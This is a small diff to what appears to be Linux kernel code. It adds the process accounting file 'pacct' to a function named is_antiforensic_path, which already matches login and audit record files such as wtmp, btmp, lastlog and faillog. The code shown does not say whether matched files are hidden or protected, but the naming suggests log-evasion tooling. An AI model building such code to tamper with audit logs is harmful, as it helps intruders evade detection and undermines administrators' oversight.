@@ -35,7 +35,8 @@ static notrace bool is_antiforensic_path(struct file *file)
         strcmp(name, "wtmp")     == 0 ||
         strcmp(name, "btmp")     == 0 ||
         strcmp(name, "lastlog")  == 0 ||
-        strcmp(name, "faillog")  == 0)
+        strcmp(name, "faillog")  == 0 ||
+        strcmp(name, "pacct")    == 0)
         return true;
 
     /* ── log files under /var/log ───────────────────────────────────── */
